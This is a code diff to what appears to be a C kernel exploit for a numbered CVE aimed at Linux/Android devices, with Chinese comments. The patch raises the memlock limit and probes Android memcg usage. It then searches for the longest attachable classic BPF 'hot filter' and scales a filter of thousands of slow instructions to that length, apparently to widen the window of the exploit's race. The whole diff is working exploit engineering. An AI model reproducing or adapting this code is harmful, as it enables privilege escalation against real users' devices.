@@ -92,6 +92,7 @@ static struct cve143204_profile g_prof;
 #define HOT_INSNS              4082U
 #define PAY_OFFSETS_INSNS      3900U
 #define HOT_X_DIVS             95U
+#define HOT_MIN_INSNS          512U
 #define LOST_LEN               96U
 #define OOO_LEN                64U
 #define PIPE_FILL_LEN          8193U
@@ -223,6 +224,9 @@ static struct sock_filter insn(uint16_t code, uint8_t jt, uint8_t jf,
 
 /* ---------------------------------------------------------- socket utils */
 
+/* 实际采用的 hot filter 指令数：开跑自检探出来的（pick_hot_insns），0 = 还没探。 */
+static unsigned int g_hot_insns;
+
 static int attach_filter_n(int fd, const struct sock_filter *prog,
                            unsigned int len)
 {
@@ -238,7 +242,8 @@ static int attach_filter_n(int fd, const struct sock_filter *prog,
 
 static int attach_filter(int fd, const struct sock_filter *prog)
 {
-    return attach_filter_n(fd, prog, BPF_MAXINSNS);
+    return attach_filter_n(fd, prog,
+                           g_hot_insns != 0U ? g_hot_insns : BPF_MAXINSNS);
 }
 
 static int detach_filter(int fd)
@@ -261,7 +266,7 @@ static unsigned int g_aux_fail;
 static int g_last_aux_err;
 #define AUX_FAIL_LIMIT 16U
 
-static int read_long_file(const char *path)
+static long read_long_file(const char *path)
 {
     char buf[64];
     FILE *f = fopen(path, "r");
@@ -275,7 +280,7 @@ static int read_long_file(const char *path)
     }
     fclose(f);
     v = strtol(buf, NULL, 10);
-    return (int)v;
+    return v;
 }
 
 static long rlim_cur(int res)
@@ -283,6 +288,13 @@ static long rlim_cur(int res)
     struct rlimit rl;
 
     return getrlimit(res, &rl) == 0 ? (long)rl.rlim_cur : -1;
+}
+
+static long rlim_max(int res)
+{
+    struct rlimit rl;
+
+    return getrlimit(res, &rl) == 0 ? (long)rl.rlim_max : -1;
 }
 
 static void probe_cgroup(void)
@@ -309,10 +321,25 @@ static void probe_cgroup(void)
         char p[512];
 
         snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.current", path);
-        printf("[*] mem current=%d", read_long_file(p));
+        printf("[*] mem current=%ld", read_long_file(p));
         snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.max", path);
-        printf(" max=%d\n", read_long_file(p));
+        printf(" max=%ld\n", read_long_file(p));
         free(path);
+    }
+    /* Android 的 memcg 在 cgroup v1 的 /dev/memcg 上，v2 里看不到 memory 控制器。 */
+    {
+        char p[512];
+
+        snprintf(p, sizeof(p),
+                 "/dev/memcg/apps/uid_%d/pid_%d/memory.usage_in_bytes",
+                 (int)getuid(), (int)getpid());
+        printf("[*] memcg apps usage=%ld", read_long_file(p));
+        snprintf(p, sizeof(p),
+                 "/dev/memcg/apps/uid_%d/pid_%d/memory.limit_in_bytes",
+                 (int)getuid(), (int)getpid());
+        printf(" limit=%ld", read_long_file(p));
+        printf(" system_usage=%ld\n",
+               read_long_file("/dev/memcg/system/memory.usage_in_bytes"));
     }
 }
 
@@ -343,10 +370,24 @@ static int probe_filter_size(unsigned int n, unsigned int *errno_out)
     return 0;
 }
 
-static void probe_env(const struct sock_filter *big)
+static void probe_env(void)
 {
     static struct sock_filter ret1[1] = { { BPF_RET | BPF_K, 0, 0, 0xffffffffU } };
-    int fd, e_af = 0, e_ret1 = 0, e_big = 0;
+    long before, hard, after;
+    struct rlimit rl;
+    int fd, e_af = 0, e_ret1 = 0, e_big = -1;
+    unsigned int e = 0;
+
+    /* BPF 程序按页计入 memcg / memlock。9.684 真机读数：memlock 软上限 64 KiB、
+     * 「2K 条能挂、4K 条 ENOMEM」。开跑前先把软上限抬到硬上限，再看还能挂多长。 */
+    before = rlim_cur(RLIMIT_MEMLOCK);
+    hard = rlim_max(RLIMIT_MEMLOCK);
+    if (getrlimit(RLIMIT_MEMLOCK, &rl) == 0) {
+        rl.rlim_cur = rl.rlim_max;
+        (void)setrlimit(RLIMIT_MEMLOCK, &rl);
+    }
+    after = rlim_cur(RLIMIT_MEMLOCK);
+    printf("[*] memlock before=%ld max=%ld after=%ld\n", before, hard, after);
 
     fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (fd < 0) {
@@ -355,32 +396,29 @@ static void probe_env(const struct sock_filter *big)
         e_ret1 = attach_filter_n(fd, ret1, 1);
         close(fd);
     }
-    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
-    if (fd < 0) {
-        e_big = errno;
-    } else {
-        e_big = attach_filter_n(fd, big, BPF_MAXINSNS);
-        close(fd);
-    }
+    if (probe_filter_size(BPF_MAXINSNS, &e) == 0)
+        e_big = (int)e;
     printf("[*] probe af_inet=%d filter1=%d filter4096=%d\n", e_af, e_ret1,
            e_big);
     {
-        static const unsigned int ladder[4] = { 64, 512, 2048, 4096 };
+        static const unsigned int ladder[9] = {
+            512, 1024, 1536, 1792, 2048, 2560, 3072, 3584, 4096
+        };
         unsigned int l;
 
         printf("[*] filter ladder:");
-        for (l = 0; l < 4; l++) {
-            unsigned int e = 0;
+        for (l = 0; l < 9; l++) {
+            unsigned int le = 0;
 
-            if (probe_filter_size(ladder[l], &e) != 0)
+            if (probe_filter_size(ladder[l], &le) != 0)
                 printf(" %u=alloc_fail", ladder[l]);
             else
-                printf(" %u=%u", ladder[l], e);
+                printf(" %u=%u", ladder[l], le);
         }
         printf("\n");
     }
-    printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%d"
-           " rmem_max=%d somaxconn=%d jit_limit=%d\n",
+    printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%ld"
+           " rmem_max=%ld somaxconn=%ld jit_limit=%ld\n",
            rlim_cur(RLIMIT_NOFILE), rlim_cur(RLIMIT_AS),
            rlim_cur(RLIMIT_MEMLOCK), rlim_cur(RLIMIT_NPROC),
            read_long_file("/proc/sys/net/core/optmem_max"),
@@ -758,12 +796,16 @@ static void close_pipes(int (*pipes)[2], unsigned int made)
 
 /* ------------------------------------------------------------ hot filter */
 
-static struct sock_filter *build_hot_filter(unsigned int x_divs)
+static struct sock_filter *build_hot_filter(unsigned int x_divs,
+                                            unsigned int total)
 {
-    struct sock_filter *p = calloc(BPF_MAXINSNS, sizeof(*p));
+    struct sock_filter *p;
     size_t i = 0, jump_over_hot, classifier;
-    unsigned int remaining, k;
+    unsigned int hot, fixed, pay, rest, k;
 
+    if (total < HOT_MIN_INSNS || total > BPF_MAXINSNS)
+        return NULL;
+    p = calloc(total, sizeof(*p));
     if (!p)
         return NULL;
     /* X = TCP payload offset (data offset field >> 4 << 2) */
@@ -777,21 +819,28 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs)
     p[i++] = insn(BPF_LD | BPF_B | BPF_IND, 0, 0, 0);
     p[i++] = insn(BPF_JMP | BPF_JEQ | BPF_K, 1, 0, (uint32_t)'P');
     jump_over_hot = i++;
-    remaining = HOT_INSNS - 1U;
-    for (k = 0; k < PAY_OFFSETS_INSNS; k++)
+    /* 热区 = 总长 - 9 条头部 - 2 条尾部（LSH/RET）- 4 条分类器。
+     * 4K 时 pay=3900 / div=95 / mod=84，与上游常量逐条一致；更短时按比例缩。 */
+    hot = total - 15U;
+    fixed = 1U + (x_divs != 0U ? 1U + x_divs : 0U);
+    rest = (unsigned int)(((unsigned long long)hot * 84ULL) / 4081ULL);
+    if (rest < 1U)
+        rest = 1U;
+    if (hot <= fixed + rest) {
+        free(p);
+        return NULL;
+    }
+    pay = hot - fixed - rest;
+    for (k = 0; k < pay; k++)
         p[i++] = insn(BPF_LD | BPF_W | BPF_ABS, 0, 0,
                       SKF_AD_OFF + SKF_AD_PAY_OFFSET);
-    remaining -= PAY_OFFSETS_INSNS;
     p[i++] = insn(BPF_LD | BPF_B | BPF_IND, 0, 0, 0);
-    remaining--;
     if (x_divs != 0U) {
         p[i++] = insn(BPF_LDX | BPF_IMM, 0, 0, 1);
-        remaining--;
         for (k = 0; k < x_divs; k++)
             p[i++] = insn(BPF_ALU | BPF_DIV | BPF_X, 0, 0, 0);
-        remaining -= x_divs;
     }
-    for (k = 0; k < remaining; k++)
+    for (k = 0; k < rest; k++)
         p[i++] = insn(BPF_ALU | BPF_MOD | BPF_K, 0, 0, UINT32_MAX);
     p[i++] = insn(BPF_ALU | BPF_LSH | BPF_K, 0, 0, 16);
     p[i++] = insn(BPF_RET | BPF_A, 0, 0, 0);
@@ -809,13 +858,53 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs)
     p[i++] = insn(BPF_JMP | BPF_JEQ | BPF_K, 0, 1, (uint32_t)'L');
     p[i++] = insn(BPF_RET | BPF_K, 0, 0, 0);
     p[i++] = insn(BPF_RET | BPF_K, 0, 0, UINT32_MAX);
-    if (i != BPF_MAXINSNS) {
+    if (i != total) {
         free(p);
         return NULL;
     }
     return p;
 }
 
+/* 用真实指令形态探测「本机还能挂多长的 hot filter」：合成的 ADD 序列与真实的
+ * 包读取 + 取模序列在 JIT 后大小不同，只有用真过滤器试才作数。
+ * 环境变量 UAR_FILTER_INSNS 可强制指定长度（调试用）。 */
+static unsigned int pick_hot_insns(unsigned int x_divs)
+{
+    static const unsigned int cand[] = { 4096, 3584, 3072, 2560, 2048,
+                                         1792, 1536, 1280, 1024, 768, 512 };
+    const char *env = getenv("UAR_FILTER_INSNS");
+    unsigned int want = 0, i;
+
+    if (env != NULL) {
+        long v = strtol(env, NULL, 10);
+
+        if (v >= (long)HOT_MIN_INSNS && v <= (long)BPF_MAXINSNS)
+            want = (unsigned int)v;
+    }
+    for (i = 0; i < sizeof(cand) / sizeof(cand[0]); i++) {
+        unsigned int n = want != 0U ? want : cand[i];
+        struct sock_filter *prog;
+        int fd, err;
+
+        prog = build_hot_filter(x_divs, n);
+        if (prog == NULL)
+            continue;
+        fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+        if (fd < 0) {
+            free(prog);
+            continue;
+        }
+        err = attach_filter_n(fd, prog, n);
+        close(fd);
+        free(prog);
+        printf("[*] hot filter try insns=%u err=%d\n", n, err);
+        if (err == 0)
+            return n;
+        if (want != 0U)
+            break;
+    }
+    return 0;
+}
 /* -------------------------------------------------------------- the race */
 
 struct old_arg {
@@ -1880,12 +1969,24 @@ int main(int argc, char **argv)
     cpus[3] = old_cpu;
     printf("[*] cpus old=%d morph=%d v=%d q=%d\n", old_cpu, morph_cpu, v_cpu,
            q_cpu);
-    filter = build_hot_filter(HOT_X_DIVS);
+    probe_env();
+    g_hot_insns = pick_hot_insns(HOT_X_DIVS);
+    if (g_hot_insns == 0U) {
+        fprintf(stderr, "[-] no attachable hot filter length\n");
+        printf("FILTER_FAIL\n");
+        fflush(stdout);
+        for (;;)
+            pause();
+    }
+    printf("[*] hot filter insns=%u (max %u)\n", g_hot_insns, BPF_MAXINSNS);
+    filter = build_hot_filter(HOT_X_DIVS, g_hot_insns);
     if (!filter) {
         fprintf(stderr, "[-] filter build failed\n");
-        return 1;
+        printf("FILTER_FAIL\n");
+        fflush(stdout);
+        for (;;)
+            pause();
     }
-    probe_env(filter);
     if (resolve_manager() != 0)
         sb_log("[*] manager resolve failed pkg=%s\n", g_mgr_pkg);
 
